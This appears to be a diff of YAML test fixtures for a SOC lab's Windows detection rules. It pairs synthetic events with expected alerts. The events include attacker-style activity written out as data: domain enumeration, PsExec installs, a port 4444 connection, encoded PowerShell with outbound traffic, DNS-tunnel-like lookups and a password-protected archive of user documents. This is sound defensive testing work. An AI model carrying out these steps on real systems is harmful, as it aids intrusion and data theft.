+    computer: '{{host}}-dc01.corp.soclab.internal'
+    events:
+      - {channel: security, id: 4769, data: {TargetUserName: '{{user}}@CORP.SOCLAB.INTERNAL', TargetDomainName: 'CORP.SOCLAB.INTERNAL', ServiceName: 'svc-sql', TicketEncryptionType: '0x17', TicketOptions: '0x40810000', IpAddress: '::ffff:{{ip}}', Status: '0x0'}}
+    expect: ['100506']
+  - id: DET-029-N
+    detection: DET-029
+    description: AES service ticket
+    computer: '{{host}}-dc01.corp.soclab.internal'
+    events:
+      - {channel: security, id: 4769, data: {TargetUserName: '{{user}}@CORP.SOCLAB.INTERNAL', ServiceName: 'svc-sql', TicketEncryptionType: '0x12', IpAddress: '::ffff:{{ip}}', Status: '0x0'}}
+    reject: ['100506']
+
+  # ---------------------------------------------------------------- discovery
+  - id: DET-030-P
+    detection: DET-030
+    description: listing Domain Admins
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\net.exe', CommandLine: 'net group "Domain Admins" /domain', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    expect: ['100601']
+  - id: DET-030-P2
+    detection: DET-030
+    description: domain trust enumeration
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\nltest.exe', CommandLine: 'nltest /domain_trusts', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    expect: ['100601']
+  - id: DET-030-N
+    detection: DET-030
+    description: mapping a network drive with net use
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\net.exe', CommandLine: 'net use S: \\corp-dc01\share', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    reject: ['100601']
+
+  - id: DET-031-P
+    detection: DET-031
+    description: several discovery utilities in a few seconds
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\whoami.exe', CommandLine: 'whoami /all', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\ipconfig.exe', CommandLine: 'ipconfig /all', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\systeminfo.exe', CommandLine: 'systeminfo', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\tasklist.exe', CommandLine: 'tasklist', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\netstat.exe', CommandLine: 'netstat -ano', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\quser.exe', CommandLine: 'quser', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    expect: ['100603']
+  - id: DET-031-N
+    detection: DET-031
+    description: two discovery utilities during troubleshooting
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\ipconfig.exe', CommandLine: 'ipconfig /all', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\netstat.exe', CommandLine: 'netstat -ano', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    reject: ['100603']
+
+  # ---------------------------------------------------------------- lateral movement
+  - id: DET-033-P
+    detection: DET-033
+    description: ADMIN$ accessed over the network
+    events:
+      - {channel: security, id: 5140, data: {SubjectUserName: '{{user}}', SubjectDomainName: 'SOCLAB', SubjectLogonId: '0x3301', IpAddress: '{{ip}}', ShareName: '\\*\ADMIN$', ObjectType: 'File'}}
+    expect: ['100701']
+  - id: DET-033-N
+    detection: DET-033
+    description: ordinary file share and a machine account
+    events:
+      - {channel: security, id: 5140, data: {SubjectUserName: '{{user}}', IpAddress: '{{ip}}', ShareName: '\\*\Public', ObjectType: 'File'}}
+      - {channel: security, id: 5140, data: {SubjectUserName: 'CORP-WS01$', IpAddress: '{{ip}}', ShareName: '\\*\C$', ObjectType: 'File'}}
+    reject: ['100701']
+
+  - id: DET-034-P
+    detection: DET-034
+    description: PsExec service installation
+    events:
+      - {channel: system, id: 7045, data: {ServiceName: 'PSEXESVC', ImagePath: '%SystemRoot%\PSEXESVC.exe', ServiceType: 'user mode service', StartType: 'demand start', AccountName: 'LocalSystem'}}
+    expect: ['100702']
+  - id: DET-034-N
+    detection: DET-034
+    description: driver service installed by Windows
+    events:
+      - {channel: system, id: 7045, data: {ServiceName: 'WinUsb', ImagePath: '\SystemRoot\System32\drivers\winusb.sys', ServiceType: 'kernel mode driver', StartType: 'demand start', AccountName: ''}}
+    reject: ['100702', '100205']
+
+  - id: DET-035-P
+    detection: DET-035
+    description: command run through PowerShell Remoting
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\HOSTNAME.EXE', CommandLine: 'hostname', ParentImage: 'C:\Windows\System32\wsmprovhost.exe', User: 'SOCLAB\{{user}}'}}
+    expect: ['100703']
+  - id: DET-035-N
+    detection: DET-035
+    description: the same command run locally
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\HOSTNAME.EXE', CommandLine: 'hostname', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    reject: ['100703']
+
+  - id: DET-036-P
+    detection: DET-036
+    description: WMI provider host starts cmd
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd.exe /c hostname', ParentImage: 'C:\Windows\System32\wbem\WmiPrvSE.exe', User: 'SOCLAB\{{user}}'}}
+    expect: ['100704']
+  - id: DET-036-N
+    detection: DET-036
+    description: WMI provider host starts a management tool
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\wbem\mofcomp.exe', CommandLine: 'mofcomp.exe file.mof', ParentImage: 'C:\Windows\System32\wbem\WmiPrvSE.exe', User: 'NT AUTHORITY\SYSTEM'}}
+    reject: ['100704']
+
+  - id: DET-037-P
+    detection: DET-037
+    description: RDP logon from an address that is not an admin workstation
+    events:
+      - {channel: security, id: 4624, data: {TargetUserName: '{{user}}', TargetDomainName: 'SOCLAB', LogonType: '10', IpAddress: '{{ip}}', AuthenticationPackageName: 'Negotiate', SubjectUserName: 'CORP-DC01$'}}
+    expect: ['100708']
+  - id: DET-037-P2
+    detection: DET-037
+    description: NTLM RDP logon from an address that is not an admin workstation
+    events:
+      - {channel: security, id: 4624, data: {TargetUserName: '{{user}}', TargetDomainName: 'SOCLAB', LogonType: '10', IpAddress: '{{ip}}', AuthenticationPackageName: 'NTLM', WorkstationName: 'KALI'}}
+    expect: ['100708']
+  - id: DET-037-N
+    detection: DET-037
+    description: RDP logon from the admin workstation
+    events:
+      - {channel: security, id: 4624, data: {TargetUserName: '{{user}}', TargetDomainName: 'SOCLAB', LogonType: '10', IpAddress: '10.10.20.30', AuthenticationPackageName: 'Negotiate'}}
+    reject: ['100708']
+
+  - id: DET-038-P2
+    detection: DET-038
+    description: NTLM logons to four computers
+    delay: 0.4
+    events:
+      - {channel: security, id: 4624, repeat: 4, computer: '{{host}}-wks{{n}}.corp.soclab.internal', data: {TargetUserName: '{{user}}', TargetDomainName: 'SOCLAB', LogonType: '3', IpAddress: '{{ip}}', AuthenticationPackageName: 'NTLM', WorkstationName: 'KALI'}}
+    expect: ['101004']
+
+  - id: DET-038-P
+    detection: DET-038
+    description: one account logging on to four computers
+    delay: 0.4
+    events:
+      - {channel: security, id: 4624, repeat: 4, computer: '{{host}}-srv{{n}}.corp.soclab.internal', data: {TargetUserName: '{{user}}', TargetDomainName: 'SOCLAB', LogonType: '3', IpAddress: '{{ip}}'}}
+    expect: ['101004']
+  - id: DET-038-N
+    detection: DET-038
+    description: repeated logons to the same file server
+    delay: 0.4
+    events:
+      - {channel: security, id: 4624, repeat: 5, data: {TargetUserName: '{{user}}', TargetDomainName: 'SOCLAB', LogonType: '3', IpAddress: '{{ip}}'}}
+    reject: ['101004']
+
+  # ---------------------------------------------------------------- command and control, collection
+  - id: DET-047-P
+    detection: DET-047
+    description: 52-character DNS label (Sysmon DNS event)
+    events:
+      - {channel: sysmon, id: 22, data: {QueryName: 'mzxw6ytboi2dsnrqgm3tknzyhe2dkmzxg44diobvgq3dqnzwgiya.data.soclab.test', QueryStatus: '0', Image: 'C:\Windows\System32\nslookup.exe', User: 'SOCLAB\{{user}}'}}
+    expect: ['100902']
+  - id: DET-047-N
+    detection: DET-047
+    description: ordinary host name lookup
+    events:
+      - {channel: sysmon, id: 22, data: {QueryName: 'download.windowsupdate.com', QueryStatus: '0', Image: 'C:\Windows\System32\svchost.exe', User: 'NT AUTHORITY\SYSTEM'}}
+    reject: ['100902', '100904']
+
+  - id: DET-048-P
+    detection: DET-048
+    description: lookup of the laboratory indicator domain
+    events:
+      - {channel: sysmon, id: 22, data: {QueryName: 'beacon.soclab-c2.test', QueryStatus: '9003', Image: 'C:\Windows\System32\nslookup.exe', User: 'SOCLAB\{{user}}'}}
+    expect: ['100904']
+
+  - id: DET-050-P
+    detection: DET-050
+    description: connection to port 4444
+    events:
+      - {channel: sysmon, id: 3, data: {Image: 'C:\Users\{{user}}\AppData\Local\Temp\a.exe', Protocol: 'tcp', Initiated: 'true', DestinationIp: '203.0.113.50', DestinationPort: '4444', ProcessGuid: '{{guid}}', User: 'SOCLAB\{{user}}'}}
+    expect: ['100907']
+  - id: DET-050-N
+    detection: DET-050
+    description: HTTPS connection
+    events:
+      - {channel: sysmon, id: 3, data: {Image: 'C:\Program Files\Mozilla Firefox\firefox.exe', Protocol: 'tcp', Initiated: 'true', DestinationIp: '203.0.113.50', DestinationPort: '443', ProcessGuid: '{{guid}}', User: 'SOCLAB\{{user}}'}}
+    reject: ['100907']
+
+  - id: DET-053-P
+    detection: DET-053
+    description: 7-Zip creating a password-protected archive
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Program Files\7-Zip\7z.exe', CommandLine: '7z.exe a -pSecret123 C:\Temp\docs.7z C:\Users\{{user}}\Documents', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    expect: ['100922']
+  - id: DET-053-N
+    detection: DET-053
+    description: 7-Zip extracting an archive
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Program Files\7-Zip\7z.exe', CommandLine: '7z.exe x C:\Temp\docs.7z -oC:\Temp\out', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}'}}
+    reject: ['100922']
+
+  # ---------------------------------------------------------------- sequences
+  - id: DET-054-P
+    detection: DET-054
+    description: encoded PowerShell then a network connection from the same process
+    delay: 1.0
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell.exe -enc RwBlAHQALQBEAGEAdABlAA==', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}', ProcessGuid: '{{guid}}'}}
+      - {channel: sysmon, id: 3, data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', Protocol: 'tcp', Initiated: 'true', DestinationIp: '203.0.113.50', DestinationPort: '80', ProcessGuid: '{{guid}}', User: 'SOCLAB\{{user}}'}}
+    expect: ['100110', '101005']
+  - id: DET-054-N
+    detection: DET-054
+    description: network connection from a different PowerShell process
+    delay: 1.0
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell.exe -enc RwBlAHQALQBEAGEAdABlAA==', ParentImage: 'C:\Windows\System32\cmd.exe', User: 'SOCLAB\{{user}}', ProcessGuid: '{{guid}}'}}
+      - {channel: sysmon, id: 3, data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', Protocol: 'tcp', Initiated: 'true', DestinationIp: '203.0.113.50', DestinationPort: '80', ProcessGuid: '{00000000-0000-0000-0000-{{user}}}', User: 'SOCLAB\{{user}}'}}
+    reject: ['101005']
+
+  - id: DET-055-P
+    detection: DET-055
+    description: task created, then PowerShell started by the Task Scheduler service
+    delay: 1.0
+    events:
+      - {channel: security, id: 4698, data: {SubjectUserName: '{{user}}', SubjectLogonId: '0x5501', TaskName: '\Updater', TaskContent: '<?xml version="1.0" encoding="UTF-16"?><Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task"><Actions Context="Author"><Exec><Command>powershell.exe</Command></Exec></Actions></Task>'}}
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell.exe -NoProfile -Command Get-Date', ParentImage: 'C:\Windows\System32\svchost.exe', ParentCommandLine: 'C:\Windows\system32\svchost.exe -k netsvcs -p -s Schedule', User: 'SOCLAB\{{user}}'}}
+    expect: ['100201', '101006']
+  - id: DET-055-N
+    detection: DET-055
+    description: Task Scheduler starts PowerShell with no new task on this host
+    events:
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell.exe -NoProfile -Command Get-Date', ParentImage: 'C:\Windows\System32\svchost.exe', ParentCommandLine: 'C:\Windows\system32\svchost.exe -k netsvcs -p -s Schedule', User: 'NT AUTHORITY\SYSTEM'}}
+    reject: ['101006']
+  # The 4698 raises DET-011 (100201) so the correlation is armed: "fired" in the results
+  # shows it; then Windows' hotpatch monitor runs, as it did on corp-ws01. The cmd.exe
+  # event also matches built-in 92052; 101006 still wins when it matches (the real event
+  # at 04:46:40 on 2026-12-22 raised 101006), so only the exclusion keeps it quiet here.
+  - id: DET-055-N2
+    detection: DET-055
+    description: a new suspicious task, then Task Scheduler runs Windows' hotpatch monitor (seen on corp-ws01)
+    delay: 1.0
+    events:
+      - {channel: security, id: 4698, data: {SubjectUserName: '{{user}}', SubjectLogonId: '0x5502', TaskName: '\Updater', TaskContent: '<?xml version="1.0" encoding="UTF-16"?><Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task"><Actions Context="Author"><Exec><Command>powershell.exe</Command></Exec></Actions></Task>'}}
+      - {channel: sysmon, id: 1, data: {Image: 'C:\Windows\System32\cmd.exe', CommandLine: '"C:\WINDOWS\system32\cmd.exe" /d /c C:\WINDOWS\system32\hpatchmonTask.cmd', ParentImage: 'C:\Windows\System32\svchost.exe', ParentCommandLine: 'C:\WINDOWS\system32\svchost.exe -k netsvcs -p -s Schedule', User: 'NT AUTHORITY\SYSTEM'}}
+    reject: ['101006']
